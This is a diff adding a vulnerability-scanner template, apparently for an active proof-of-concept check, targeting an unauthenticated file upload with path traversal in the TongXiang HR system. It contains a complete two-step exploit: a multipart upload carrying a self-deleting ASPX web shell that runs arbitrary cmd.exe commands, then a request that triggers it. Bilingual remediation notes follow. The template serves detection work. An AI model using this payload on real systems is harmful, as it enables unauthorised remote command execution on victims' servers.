@@ -1,0 +1,69 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-tongxiang-hdluploadfile-rce
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/MobileService/Web/Handler/hdlUploadFile.ashx?puser=../../../Style/ts7f3a9c2e8b1d4p6'
+    Headers: 'Content-Type: multipart/form-data; boundary=TssPocTx1'
+    PostData: "--TssPocTx1\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"ts7f3a9c2e8b1d4p6.aspx\"\r\nContent-Type: text/plain\r\n\r\n<%@ Page Language=\"Jscript\" validateRequest=\"false\" %>\r\n<%\r\nvar c=new System.Diagnostics.ProcessStartInfo(\"cmd\");\r\nvar e=new System.Diagnostics.Process();\nvar out:System.IO.StreamReader,EI:System.IO.StreamReader;\r\nc.UseShellExecute=false;\r\nc.RedirectStandardOutput=true;\r\nc.RedirectStandardError=true;\r\ne.StartInfo=c;\r\nc.Arguments=\"/c \" + Request.Item[\"cmd\"];\r\ne.Start();\r\nout=e.StandardOutput;\r\nEI=e.StandardError;\r\ne.Close();\r\nResponse.Write(out.ReadToEnd() + EI.ReadToEnd());\r\nSystem.IO.File.Delete(Request.PhysicalPath);\r\nResponse.End();%>\r\n--TssPocTx1--\r\n"
+    AdditionalParams: ''
+    Remark: puser 参数控制落盘目录，上传执行一次命令即自删除的 aspx 探针
+    ExecuteCondition: ''
+  - Method: GET
+    Url: '/Style/ts7f3a9c2e8b1d4p6/ts7f3a9c2e8b1d4p6.aspx?cmd=echo ts7f3a9c2e8b1d4p6'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取探针并带 cmd 参数，验证标记回显（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: 同享
+Lang: []
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 同享人力资源管理系统 hdlUploadFile.ashx 任意文件上传（取回验证）
+    Description: |
+      同享人力资源管理系统 /MobileService/Web/Handler/hdlUploadFile.ashx 的 puser 参数
+      可 ../ 穿越控制落盘目录，上传 aspx 文件直接被解析执行。
+      判定依据（两步取回验证）：第 1 步上传执行 cmd 参数命令并自删除的 aspx 探针，
+      第 2 步 GET 探针并带 cmd=echo ts7f3a9c2e8b1d4p6；只有 aspx 真的被解析执行、响应包含
+      标记才判定漏洞，误报率极低；探针执行一次即自删除，不在目标留下可利用文件。
+      已知边界：仅适用 Windows/IIS 部署；puser 落盘路径形态与版本相关。
+    Solution: |
+      对 hdlUploadFile.ashx 做鉴权，puser 过滤路径分隔符；上传目录禁用脚本解析。
+  en:
+    Name: TongXiang HR System hdlUploadFile.ashx Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      The puser parameter of TongXiang HR /MobileService/Web/Handler/hdlUploadFile.ashx allows ../
+      traversal to control the upload directory; uploaded aspx files are parsed directly.
+      Detection (two-step fetch-back): step 1 uploads a self-deleting aspx probe that runs the cmd
+      parameter, step 2 GETs the probe with cmd=echo ts7f3a9c2e8b1d4p6; a hit requires the aspx to
+      actually execute and echo the marker. The probe self-deletes after one run.
+      Known limits: Windows/IIS deployments only; the puser path form varies by version.
+    Solution: |
+      Add auth to the handler, reject path separators in puser, and disable script parsing in upload
+      directories.
